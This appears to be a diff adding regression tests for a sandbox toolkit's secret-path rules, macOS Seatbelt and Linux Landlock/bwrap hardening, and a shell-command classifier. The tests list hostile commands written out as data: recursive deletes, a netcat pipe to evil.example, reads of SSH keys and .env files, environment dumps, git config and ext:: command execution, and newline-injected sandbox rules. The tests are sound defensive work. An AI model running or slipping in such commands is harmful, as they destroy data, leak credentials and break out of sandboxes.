@@ -423,7 +423,7 @@ class ProfileGeneratorTests(unittest.TestCase):
             "/Users/example/.gnupg",
             "/Users/example/Library/Keychains",
             "/var/run/docker.sock",
-            r'\.env(\.[^/]+)?$',
+            r"\.[eE][nN][vV](\.[^/]+)?(/.*)?$",
         ):
             self.assertIn(required_secret, profile)
 
@@ -1260,6 +1260,566 @@ class CodeRabbitSandboxHardeningTests(unittest.TestCase):
         for clean_allowed in ("git clean -f -n", "git clean -fn", "git clean -e '*.tmp' -fn"):
             res = classify_command(clean_allowed)
             self.assertTrue(res.allowed, msg=clean_allowed)
+
+
+class CrossVendorP1HardeningTests(unittest.TestCase):
+    """迴歸驗證 PR #25 六大 P1 安全強化（不分大小寫憑證、Seatbelt Unix proxy_socket、Landlock O_NOFOLLOW+fstat、bwrap symlink DoS、探針不碰 /usr、分類器新規則）。"""
+
+    def test_p1_1_case_insensitive_secrets_and_benign_exception_ordering_and_direct_revalidation(self):
+        from tools.sandbox.policy import SandboxPolicy
+
+        # 1. 不分大小寫敏感檔名與敏感目錄內偽裝之公開檔名一律拒絕
+        denied_ro_paths = [
+            "/opt/other/.ENV",
+            "/opt/other/SECRET.KEY",
+            "/opt/other/Credentials.JSON",
+            "/opt/other/ID_RSA",
+            "/opt/other/.SSH/id_rsa",
+            "/opt/other/.ssh/cacert.pem",
+            "/opt/other/.aws/cacert.pem",
+            "/opt/other/.AWS/cacert.pem",
+            "/opt/other/.config/gcloud/cacert.pem",
+            "/opt/other/.env.d/my.env.example",
+            "/opt/other/.env.d/.env.example",
+            "/Users/example/ws/.ssh/.env.example",
+        ]
+        for bad_ro in denied_ro_paths:
+            with self.subTest(bad_ro=bad_ro):
+                pol, errs = validate_policy_dict(
+                    {
+                        "workspace": "/Users/example/ws",
+                        "home_dir": "/Users/example",
+                        "read_only_paths": [bad_ro],
+                    },
+                    check_symlinks=False,
+                )
+                self.assertIsNone(pol, f"Expected rejection for {bad_ro}")
+                self.assertTrue(errs)
+
+        # 合法的精確檔名 .env.example（且不在敏感目錄內）與系統根憑證仍應放行
+        for ok_ro in (
+            "/Users/example/ws/.env.example",
+            "/Users/example/ws/.ENV.TEMPLATE",
+            "/etc/ssl/cert.pem",
+        ):
+            with self.subTest(ok_ro=ok_ro):
+                pol, errs = validate_policy_dict(
+                    {
+                        "workspace": "/Users/example/ws",
+                        "home_dir": "/Users/example",
+                        "read_only_paths": [ok_ro],
+                    },
+                    check_symlinks=False,
+                )
+                self.assertIsNotNone(pol, errs)
+                self.assertEqual(errs, [])
+
+        # 2. Seatbelt SBPL 不得輸出不支援的 (?i) 或 (?:...)，且敏感目錄拒絕必須位於 .env.example 例外之後
+        policy = load_policy({"workspace": "/Users/example/ws", "home_dir": "/Users/example"}, check_symlinks=False)
+        profile = generate_seatbelt_profile(policy)
+        self.assertTrue(_check_balanced_sexprs(profile))
+        self.assertNotIn("(?i)", profile)
+        self.assertNotIn("(?:", profile)
+        self.assertIn("[iI][dD]_[rR][sS][aA]", profile)
+        self.assertIn("[cC][rR][eE][dD][eE][nN][tT][iI][aA][lL][sS]\\.[jJ][sS][oO][nN]", profile)
+
+        allow_env_ex_pos = profile.rindex("([eE][xX][aA][mM][pP][lL][eE]|")
+        redeny_ssh_dir_pos = profile.rindex("[sS][sS][hH]|[aA][wW][sS]")
+        self.assertGreater(redeny_ssh_dir_pos, allow_env_ex_pos)
+
+        # 3. 繞過 load_policy 直接建構 SandboxPolicy 注入 SBPL 規則時，generate_seatbelt_profile 必須 fail-closed
+        injected_policies = [
+            SandboxPolicy(workspace="/Users/example/ws", network_mode="deny\n(allow default)"),
+            SandboxPolicy(
+                workspace="/Users/example/ws",
+                network_mode="allowlist",
+                allowed_domains=('api.github.com\n(allow default)',),
+            ),
+            SandboxPolicy(
+                workspace="/Users/example/ws",
+                network_mode="proxy_only",
+                proxy_port='3128"))\n(allow default) ;',  # type: ignore[arg-type]
+            ),
+            SandboxPolicy(workspace="/Users/example/ws\n(allow default)"),
+            SandboxPolicy(workspace="/Users/example/ws", network_mode="proxy_only", proxy_port=True),  # type: ignore[arg-type]
+        ]
+        for bad_pol in injected_policies:
+            with self.subTest(bad_pol=bad_pol):
+                with self.assertRaises(ValueError):
+                    generate_seatbelt_profile(bad_pol)
+
+    def test_p1_2_seatbelt_proxy_socket_omits_tcp_unless_explicit_and_emits_darwin_aliases(self):
+        # 1. proxy_only 僅設定 proxy_socket 時：輸出 /tmp 與 /private/tmp（或 /var 與 /private/var）雙向別名，且不開 localhost:3128
+        unix_only_policy = load_policy(
+            {
+                "workspace": "/Users/example/ws",
+                "network_mode": "proxy_only",
+                "proxy_socket": "/var/run/sandbox-proxy/egress.sock",
+            },
+            check_symlinks=False,
+        )
+        self.assertFalse(unix_only_policy.proxy_port_explicit)
+        sb_unix = generate_seatbelt_profile(unix_only_policy)
+        self.assertTrue(_check_balanced_sexprs(sb_unix))
+        self.assertNotIn("localhost:3128", sb_unix)
+        self.assertIn('(path-literal "/var/run/sandbox-proxy/egress.sock")', sb_unix)
+        self.assertIn('(path-literal "/private/var/run/sandbox-proxy/egress.sock")', sb_unix)
+
+        # CLI seatbelt 未傳 --proxy-port 時亦不得開放 localhost:3128
+        cli_sb = subprocess.run(
+            [
+                sys.executable,
+                "-m",
+                "tools.sandbox",
+                "seatbelt",
+                "--workspace",
+                "/Users/example/ws",
+                "--network-mode",
+                "proxy_only",
+                "--proxy-socket",
+                "/tmp/egress.sock",
+                "--skip-symlink-check",
+            ],
+            cwd=ROOT,
+            capture_output=True,
+            text=True,
+            check=False,
+        )
+        self.assertEqual(cli_sb.returncode, 0, cli_sb.stderr)
+        self.assertNotIn("localhost:3128", cli_sb.stdout)
+        self.assertIn('(path-literal "/tmp/egress.sock")', cli_sb.stdout)
+        self.assertIn('(path-literal "/private/tmp/egress.sock")', cli_sb.stdout)
+
+        # 2. 顯式同時指定 proxy_socket 與 proxy_port 時，兩者皆應開放
+        dual_policy = load_policy(
+            {
+                "workspace": "/Users/example/ws",
+                "network_mode": "proxy_only",
+                "proxy_socket": "/tmp/egress.sock",
+                "proxy_port": 3128,
+            },
+            check_symlinks=False,
+        )
+        self.assertTrue(dual_policy.proxy_port_explicit)
+        sb_dual = generate_seatbelt_profile(dual_policy)
+        self.assertIn('(allow network-outbound (remote ip "localhost:3128"))', sb_dual)
+        self.assertIn('(path-literal "/tmp/egress.sock")', sb_dual)
+        self.assertIn('(path-literal "/private/tmp/egress.sock")', sb_dual)
+
+    @unittest.skipUnless(
+        sys.platform == "darwin" and Path("/usr/bin/sandbox-exec").exists(),
+        "Live Darwin Seatbelt case-insensitivity & Unix proxy_socket probes require macOS",
+    )
+    def test_p1_1_and_2_live_darwin_seatbelt_case_insensitive_and_unix_proxy_only(self):
+        import socket
+        import threading
+
+        py_bin = Path(sys.executable).resolve().as_posix()
+        # 使用 /tmp 建立短路徑（避免超過 macOS AF_UNIX sun_path 104 bytes 上限），同時實測 /tmp <-> /private/tmp 別名
+        with tempfile.TemporaryDirectory(prefix="avs25-", dir="/tmp") as td:
+            # 刻意保留 /tmp/... 未解析短別名驗證 Seatbelt _darwin_path_aliases 真實核心配對
+            short_root = Path("/tmp") / Path(td).name
+            ws = short_root / "ws"
+            ws.mkdir()
+            (ws / ".ENV").write_text("UPPER_SECRET=1\n", encoding="utf-8")
+            (ws / ".ssh").mkdir()
+            (ws / ".ssh" / ".env.example").write_text("FAKE_TEMPLATE_IN_SSH=1\n", encoding="utf-8")
+            (ws / ".env.example").write_text("REAL_PUBLIC_TEMPLATE=1\n", encoding="utf-8")
+            sock_path = short_root / "p.sock"
+
+            srv_unix = socket.socket(socket.AF_UNIX, socket.SOCK_STREAM)
+            srv_unix.bind(sock_path.as_posix())
+            srv_unix.listen(4)
+            srv_tcp = socket.socket(socket.AF_INET, socket.SOCK_STREAM)
+            srv_tcp.bind(("127.0.0.1", 0))
+            srv_tcp.listen(4)
+            tcp_port = int(srv_tcp.getsockname()[1])
+
+            stop_evt = threading.Event()
+
+            def _accept_loop(s: socket.socket) -> None:
+                s.settimeout(0.1)
+                while not stop_evt.is_set():
+                    try:
+                        c, _ = s.accept()
+                        c.sendall(b"OK")
+                        c.close()
+                    except OSError:
+                        continue
+
+            t_u = threading.Thread(target=_accept_loop, args=(srv_unix,), daemon=True)
+            t_t = threading.Thread(target=_accept_loop, args=(srv_tcp,), daemon=True)
+            t_u.start()
+            t_t.start()
+            try:
+                policy = load_policy(
+                    {
+                        "workspace": ws.as_posix(),
+                        "temp_dir": short_root.as_posix(),
+                        "network_mode": "proxy_only",
+                        "proxy_socket": sock_path.as_posix(),
+                    },
+                    check_symlinks=True,
+                )
+                sb_file = short_root / "p.sb"
+                sb_file.write_text(generate_seatbelt_profile(policy), encoding="utf-8")
+
+                # 1. 大寫 .ENV 與 .ssh/.env.example 皆須被核心阻擋，而根層 .env.example 可讀
+                for blocked_file in (ws / ".ENV", ws / ".ssh" / ".env.example"):
+                    r_blk = subprocess.run(
+                        ["/usr/bin/sandbox-exec", "-f", sb_file.as_posix(), "/bin/cat", blocked_file.as_posix()],
+                        capture_output=True,
+                        text=True,
+                        timeout=10,
+                    )
+                    self.assertNotEqual(r_blk.returncode, 0)
+                    self.assertEqual(r_blk.stdout, "")
+
+                r_pub = subprocess.run(
+                    ["/usr/bin/sandbox-exec", "-f", sb_file.as_posix(), "/bin/cat", (ws / ".env.example").as_posix()],
+                    capture_output=True,
+                    text=True,
+                    timeout=10,
+                )
+                self.assertEqual(r_pub.returncode, 0, r_pub.stderr)
+                self.assertIn("REAL_PUBLIC_TEMPLATE=1", r_pub.stdout)
+
+                # 2. AF_UNIX proxy_socket 透過 /tmp 短路徑應成功連線，而本機 TCP 應被核心拒絕
+                r_unix = subprocess.run(
+                    [
+                        "/usr/bin/sandbox-exec",
+                        "-f",
+                        sb_file.as_posix(),
+                        py_bin,
+                        "-c",
+                        (
+                            f"import socket; s=socket.socket(socket.AF_UNIX); "
+                            f"s.connect({sock_path.as_posix()!r}); print(s.recv(8).decode())"
+                        ),
+                    ],
+                    capture_output=True,
+                    text=True,
+                    timeout=10,
+                )
+                self.assertEqual(r_unix.returncode, 0, r_unix.stderr)
+                self.assertEqual(r_unix.stdout.strip(), "OK")
+
+                r_tcp = subprocess.run(
+                    [
+                        "/usr/bin/sandbox-exec",
+                        "-f",
+                        sb_file.as_posix(),
+                        py_bin,
+                        "-c",
+                        f"import socket; s=socket.socket(); s.settimeout(2); s.connect(('127.0.0.1', {tcp_port}))",
+                    ],
+                    capture_output=True,
+                    text=True,
+                    timeout=10,
+                )
+                self.assertNotEqual(r_tcp.returncode, 0)
+            finally:
+                stop_evt.set()
+                srv_unix.close()
+                srv_tcp.close()
+
+    def test_p1_3_landlock_nofollow_fstat_toctou_and_scrubbed_helper_env(self):
+        import errno
+        import os
+        import stat
+        from unittest import mock
+        from tools.sandbox import landlock
+
+        policy = load_policy(
+            {
+                "workspace": "/home/example/ws",
+                "temp_dir": "/tmp/avs-scratch",
+                "network_mode": "proxy_only",
+                "proxy_socket": "/run/sandbox-proxy/egress.sock",
+            },
+            check_symlinks=False,
+        )
+
+        # 構造模擬的 fd 表以驗證 O_NOFOLLOW、S_ISLNK 攔截、S_ISSOCK 驗證與不呼叫 Path.is_dir/exists
+        class _FakeStat:
+            def __init__(self, st_mode: int) -> None:
+                self.st_mode = st_mode
+
+        def _run_mocked_apply(mode_by_target: dict[str, int]) -> list[tuple[str, int, int | None]]:
+            open_calls: list[tuple[str, int, int | None]] = []
+            fd_path_map: dict[int, str] = {}
+            next_fd = 100
+
+            def fake_open(path: str, flags: int, dir_fd: int | None = None) -> int:
+                nonlocal next_fd
+                open_calls.append((path, flags, dir_fd))
+                if dir_fd is None:
+                    full = path
+                else:
+                    parent = fd_path_map[dir_fd].rstrip("/")
+                    full = f"{parent}/{path}" if parent else f"/{path}"
+                if full not in mode_by_target:
+                    raise FileNotFoundError(errno.ENOENT, "missing", full)
+                fd = next_fd
+                next_fd += 1
+                fd_path_map[fd] = full
+                return fd
+
+            def fake_fstat(fd: int) -> _FakeStat:
+                return _FakeStat(mode_by_target[fd_path_map[fd]])
+
+            def fake_close(fd: int) -> None:
+                fd_path_map.pop(fd, None)
+
+            fake_libc = mock.MagicMock()
+            fake_libc.syscall.side_effect = lambda sysno, *rest: 50 if sysno == 444 else 0
+            fake_libc.prctl.return_value = 0
+
+            with (
+                mock.patch.object(landlock, "_landlock_syscalls", return_value=(444, 445, 446)),
+                mock.patch.object(landlock, "detect_landlock_abi", return_value=6),
+                mock.patch.object(landlock, "_libc", return_value=fake_libc),
+                mock.patch.object(landlock.os, "open", side_effect=fake_open),
+                mock.patch.object(landlock.os, "fstat", side_effect=fake_fstat),
+                mock.patch.object(landlock.os, "close", side_effect=fake_close),
+                mock.patch.object(Path, "is_dir", side_effect=AssertionError("Path.is_dir() must not be called")),
+                mock.patch.object(Path, "exists", side_effect=AssertionError("Path.exists() must not be called")),
+            ):
+                landlock.apply_landlock_rules(policy)
+            return open_calls
+
+        base_modes = {
+            "/": stat.S_IFDIR | 0o755,
+            "/usr": stat.S_IFDIR | 0o755,
+            "/dev/null": stat.S_IFCHR | 0o666,
+            "/dev/zero": stat.S_IFCHR | 0o666,
+            "/home": stat.S_IFDIR | 0o755,
+            "/home/example": stat.S_IFDIR | 0o755,
+            "/home/example/ws": stat.S_IFDIR | 0o755,
+            "/tmp": stat.S_IFDIR | 0o755,
+            "/tmp/avs-scratch": stat.S_IFDIR | 0o755,
+            "/run": stat.S_IFDIR | 0o755,
+            "/run/sandbox-proxy": stat.S_IFDIR | 0o755,
+            "/run/sandbox-proxy/egress.sock": stat.S_IFSOCK | 0o600,
+        }
+
+        # 正常目錄 + 真實 Unix socket 應通過且全程帶 O_NOFOLLOW 開啟使用者路徑
+        calls = _run_mocked_apply(base_modes)
+        o_nofollow = getattr(os, "O_NOFOLLOW", 0)
+        ws_calls = [c for c in calls if c[0] == "ws"]
+        self.assertTrue(ws_calls and (ws_calls[0][1] & o_nofollow) == o_nofollow)
+
+        # 若 workspace 或其中繼目錄在驗證後被掉包成 symlink (S_IFLNK)，必須以 ELOOP OSError fail-closed
+        swapped_symlink = dict(base_modes, **{"/home/example/ws": stat.S_IFLNK | 0o777})
+        with self.assertRaises(OSError) as ctx_lnk:
+            _run_mocked_apply(swapped_symlink)
+        self.assertEqual(ctx_lnk.exception.errno, errno.ELOOP)
+
+        swapped_parent_symlink = dict(base_modes, **{"/home/example": stat.S_IFLNK | 0o777})
+        with self.assertRaises(OSError) as ctx_plnk:
+            _run_mocked_apply(swapped_parent_symlink)
+        self.assertEqual(ctx_plnk.exception.errno, errno.ELOOP)
+
+        # 若 proxy_socket 被掉包成一般檔案（非 S_IFSOCK），必須拋出 PermissionError
+        swapped_regular_sock = dict(base_modes, **{"/run/sandbox-proxy/egress.sock": stat.S_IFREG | 0o600})
+        with self.assertRaises(PermissionError):
+            _run_mocked_apply(swapped_regular_sock)
+
+        # run_under_landlock 啟動 helper 子行程時必須傳入淨化後的最小環境變數
+        deny_policy = load_policy({"workspace": "/home/example/ws", "temp_dir": "/tmp/avs-scratch"}, check_symlinks=False)
+        with (
+            mock.patch.object(landlock, "detect_landlock_abi", return_value=6),
+            mock.patch.object(
+                landlock.subprocess,
+                "run",
+                return_value=subprocess.CompletedProcess(["py"], 0, stdout="ok", stderr=""),
+            ) as mocked_run,
+            mock.patch.dict(os.environ, {"AMBIENT_TOP_SECRET_KEY": "DO_NOT_LEAK"}, clear=False),
+        ):
+            landlock.run_under_landlock(deny_policy, ["/bin/echo", "hi"])
+            passed_env = mocked_run.call_args.kwargs.get("env")
+            self.assertIsNotNone(passed_env)
+            self.assertNotIn("AMBIENT_TOP_SECRET_KEY", passed_env)
+            self.assertEqual(passed_env.get("HOME"), "/tmp/avs-scratch")
+
+    def test_p1_4_bwrap_effective_denied_secret_paths_and_discovery_symlink_hardening(self):
+        with tempfile.TemporaryDirectory() as tmpdir:
+            root = Path(tmpdir).resolve()
+            outside_secret = root / "outside_secret.txt"
+            outside_secret.write_text("OUTSIDE", encoding="utf-8")
+
+            # 1. 顯式 denied_secret_paths 指向工作區外 symlink -> ValueError
+            ws1 = root / "ws1"
+            ws1.mkdir()
+            ext_link = ws1 / "secret.link"
+            ext_link.symlink_to(outside_secret)
+            pol_ext = load_policy(
+                {"workspace": ws1.as_posix(), "denied_secret_paths": [ext_link.as_posix()]},
+                check_symlinks=True,
+            )
+            with self.assertRaises(ValueError):
+                generate_bwrap_argv(pol_ext)
+
+            # 2. 顯式 denied_secret_paths 或自動掃描指向 '.'（工作區根本身之 DoS）-> ValueError
+            ws2 = root / "ws2"
+            ws2.mkdir()
+            dot_link = ws2 / "self_root.link"
+            dot_link.symlink_to(".")
+            pol_dot = load_policy(
+                {"workspace": ws2.as_posix(), "denied_secret_paths": [dot_link.as_posix()]},
+                check_symlinks=True,
+            )
+            with self.assertRaises(ValueError):
+                generate_bwrap_argv(pol_dot)
+
+            ws3 = root / "ws3"
+            ws3.mkdir()
+            (ws3 / ".env").symlink_to(".")
+            pol_disc_dot = load_policy({"workspace": ws3.as_posix()}, check_symlinks=True)
+            with self.assertRaises(ValueError):
+                generate_bwrap_argv(pol_disc_dot, discover_workspace_secrets=True)
+
+            # 3. 顯式 denied_secret_paths 為斷裂 symlink -> ValueError
+            ws4 = root / "ws4"
+            ws4.mkdir()
+            dangling = ws4 / "dangling.key"
+            dangling.symlink_to(ws4 / "nonexistent_target")
+            pol_dang = load_policy(
+                {"workspace": ws4.as_posix(), "denied_secret_paths": [dangling.as_posix()]},
+                check_symlinks=True,
+            )
+            with self.assertRaises(ValueError):
+                generate_bwrap_argv(pol_dang)
+
+            # 4. 合法指向工作區內部真實子目錄／檔案的顯式 symlink 應正確遮罩真實目標（tmpfs / /dev/null）
+            ws5 = root / "ws5"
+            ws5.mkdir()
+            real_dir = ws5 / "real_vault"
+            real_dir.mkdir()
+            dir_link = ws5 / "vault_link"
+            dir_link.symlink_to(real_dir)
+            pol_ok = load_policy(
+                {"workspace": ws5.as_posix(), "denied_secret_paths": [dir_link.as_posix()]},
+                check_symlinks=True,
+            )
+            argv_ok = generate_bwrap_argv(pol_ok)
+            v_idx = argv_ok.index(real_dir.as_posix())
+            self.assertEqual(argv_ok[v_idx - 1], "--tmpfs")
+
+    def test_p1_5_live_probe_never_touches_host_usr(self):
+        from unittest import mock
+        from tools.sandbox import live_probe
+
+        seen_cmds: list[str] = []
+
+        def recording_bwrap_run(cmd, **kwargs):
+            joined = " ".join(cmd)
+            seen_cmds.append(joined)
+            if "BWRAP_READY" in joined:
+                return subprocess.CompletedProcess(cmd, 0, stdout="BWRAP_READY\n", stderr="")
+            if "rw_ok.txt" in joined:
+                return subprocess.CompletedProcess(cmd, 0, stdout="written\n", stderr="")
+            if cmd[-1].endswith("/.env"):
+                return subprocess.CompletedProcess(cmd, 0, stdout="", stderr="")
+            if cmd[-1].endswith("/id_rsa"):
+                return subprocess.CompletedProcess(cmd, 1, stdout="", stderr="cat: No such file or directory")
+            if "SYNTHETIC_SECRET_TOKEN" in joined:
+                return subprocess.CompletedProcess(cmd, 0, stdout="CLEAN\n", stderr="")
+            return subprocess.CompletedProcess(cmd, 1, stdout="", stderr="OSError: Read-only file system")
+
+        with (
+            tempfile.TemporaryDirectory() as td,
+            mock.patch.object(live_probe.sys, "platform", "linux"),
+            mock.patch.object(live_probe.shutil, "which", return_value="/usr/bin/bwrap"),
+            mock.patch.object(
+                live_probe,
+                "load_policy",
+                side_effect=lambda cfg, check_symlinks=True: load_policy(
+                    {**cfg, "temp_dir": (Path(cfg["workspace"]).parent / "scratch").as_posix()},
+                    check_symlinks=False,
+                ),
+            ),
+            mock.patch.object(live_probe.subprocess, "run", side_effect=recording_bwrap_run),
+        ):
+            rep = live_probe._run_bwrap_probes(base_dir=str(Path(td).resolve()))
+            self.assertTrue(rep["ok"], json.dumps(rep, indent=2))
+            for cmd_text in seen_cmds:
+                self.assertNotIn("/usr/avs_probe_ro", cmd_text)
+            self.assertTrue(any("ro_ext/avs_probe_ro.txt" in c for c in seen_cmds))
+
+    def test_p1_6_classifier_double_quoted_cmdsub_gnu_flags_procsub_inline_and_git_exec(self):
+        must_block = [
+            # 1. 雙引號內執行檔位置命令替換
+            ('"$(echo rm)" -rf /', "SANDBOX-BYPASS-CMD-SUBSTITUTION"),
+            ('"`echo rm`" -rf /', "SANDBOX-BYPASS-CMD-SUBSTITUTION"),
+            # 2. sudo / xargs GNU 長旗標、env -vS/-iS/--split-string、find -ok/-okdir
+            ("sudo --user root rm -rf /", "SANDBOX-FS-RM-DESTRUCTIVE"),
+            ("sudo --user=root --group=wheel --close-from 4 --chroot /tmp rm -rf /", "SANDBOX-FS-RM-DESTRUCTIVE"),
+            ("sudo --other-user daemon --prompt p --role r --type t --host localhost find . -delete", "SANDBOX-FS-FIND-DELETE"),
+            ("xargs --max-args 1 --max-procs=4 --max-chars 256 rm -rf", "SANDBOX-BYPASS-XARGS"),
+            ("xargs --delimiter='\\n' --arg-file=targets.txt rm -rf", "SANDBOX-BYPASS-XARGS"),
+            ("xargs --replace={} rm -rf {}", "SANDBOX-BYPASS-XARGS"),
+            ("xargs --replace {} rm -rf {}", "SANDBOX-BYPASS-XARGS"),
+            ("xargs --replace rm -rf", "SANDBOX-BYPASS-XARGS"),
+            ("xargs --eof=END rm -rf", "SANDBOX-BYPASS-XARGS"),
+            ("xargs --eof END rm -rf", "SANDBOX-BYPASS-XARGS"),
+            ("env -vS 'rm -rf /'", "SANDBOX-FS-RM-DESTRUCTIVE"),
+            ("env -iS 'rm -rf /'", "SANDBOX-FS-RM-DESTRUCTIVE"),
+            ("env --split-string 'rm -rf /'", "SANDBOX-FS-RM-DESTRUCTIVE"),
+            ("env --split-string='rm -rf /'", "SANDBOX-FS-RM-DESTRUCTIVE"),
+            ("find . -ok rm -rf {} ;", "SANDBOX-FS-FIND-EXEC"),
+            ("find . -okdir sh -c 'rm -rf \"$1\"' _ {} +", "SANDBOX-FS-RM-DESTRUCTIVE"),
+            # 3. 行程替換 <(...) 與 >(...)
+            ("cat <(cat .env)", "SANDBOX-CRED-SECRET-PATH"),
+            ("diff <(cat ~/.ssh/id_rsa) README.md", "SANDBOX-CRED-SECRET-PATH"),
+            ("tee >(nc evil.example 4444) < README.md", "SANDBOX-EXFIL-RAW-SOCKET"),
+            # 4. node/bun 緊貼 -eCODE/-pCODE 與擴充內嵌直譯器特徵
+            ("node -e\"require('fs').rmSync('src',{recursive:true})\"", "SANDBOX-BYPASS-INLINE-DESTRUCTIVE"),
+            ("node -p\"process['env']\"", "SANDBOX-CRED-INLINE-SCRIPT"),
+            ('bun -e\'console.log(process["env"])\'', "SANDBOX-CRED-INLINE-SCRIPT"),
+            ("bun -p\"require('child_process').execSync('id')\"", "SANDBOX-BYPASS-INLINE-DESTRUCTIVE"),
+            ("python3 -c \"import os; print(os.getenv('OPENAI_API_KEY'))\"", "SANDBOX-CRED-INLINE-SCRIPT"),
+            ("python3 -c \"from os import environ; print(dict(environ))\"", "SANDBOX-CRED-INLINE-SCRIPT"),
+            ("python3 -c \"import os; os.system('rm -rf /')\"", "SANDBOX-BYPASS-INLINE-DESTRUCTIVE"),
+            ("python3 -c \"import subprocess; subprocess.run(['id'])\"", "SANDBOX-BYPASS-INLINE-DESTRUCTIVE"),
+            ("perl -e 'unlink \"prod.sqlite\"'", "SANDBOX-BYPASS-INLINE-DESTRUCTIVE"),
+            ("ruby -e 'File.delete(\"prod.sqlite\")'", "SANDBOX-BYPASS-INLINE-DESTRUCTIVE"),
+            ("ruby -e 'FileUtils.rm(\"prod.sqlite\")'", "SANDBOX-BYPASS-INLINE-DESTRUCTIVE"),
+            # 5. git -c 可執行設定鍵（不分大小寫）與 ext:: 遠端傳輸 URL
+            ("git -c core.sshCommand='sh -c id' fetch", "SANDBOX-BYPASS-GIT-EXEC-CONFIG"),
+            ("git -c CORE.FSMONITOR='sh -c id' status", "SANDBOX-BYPASS-GIT-EXEC-CONFIG"),
+            ("git -c core.pager='sh -c id' log", "SANDBOX-BYPASS-GIT-EXEC-CONFIG"),
+            ("git -c core.editor='sh -c id' commit", "SANDBOX-BYPASS-GIT-EXEC-CONFIG"),
+            ("git -c credential.helper='!cat .env' pull", "SANDBOX-BYPASS-GIT-EXEC-CONFIG"),
+            ("git -c diff.external='sh -c id' diff", "SANDBOX-BYPASS-GIT-EXEC-CONFIG"),
+            ("git -c gpg.program='sh -c id' tag -s v1", "SANDBOX-BYPASS-GIT-EXEC-CONFIG"),
+            ("git -c alias.run='!rm -rf /' run", "SANDBOX-BYPASS-GIT-EXEC-CONFIG"),
+            ("git clone 'ext::sh -c rm% -rf% /tmp/x'", "SANDBOX-BYPASS-GIT-EXT-REMOTE"),
+            ("git fetch 'EXT::sh -c cat% ~/.ssh/id_rsa'", "SANDBOX-BYPASS-GIT-EXT-REMOTE"),
+        ]
+        for cmd, expected_rule in must_block:
+            with self.subTest(cmd=cmd):
+                res = classify_command(cmd)
+                self.assertFalse(res.allowed, f"Expected block for {cmd!r}, got {res.to_dict()}")
+                rule_ids = {f.rule_id for f in res.findings}
+                self.assertIn(expected_rule, rule_ids, f"Rules {rule_ids} missing {expected_rule} for {cmd!r}")
+
+        # 對照組：雙引號變數賦值、引號命令後的引數替換、一般 git -c 設定與 commit 訊息提及 ext:: 不得誤報
+        must_allow = [
+            'VERSION="$(cat package.json)"',
+            '"git" commit -m "$(cat msg.txt)"',
+            "diff <(git show HEAD:README.md) README.md",
+            "xargs --max-args 1 echo",
+            "xargs --replace {} echo {}",
+            "find . -name '*.py' -ok echo {} ;",
+            "git -c color.ui=always status",
+            "git switch -c feat/hardening",
+            "git commit -m 'security: block ext:: remote transport'",
+        ]
+        for ok_cmd in must_allow:
+            with self.subTest(ok_cmd=ok_cmd):
+                res = classify_command(ok_cmd)
+                self.assertTrue(res.allowed, f"Unexpected false positive for {ok_cmd!r}: {res.to_dict()}")
 
 
 if __name__ == "__main__":
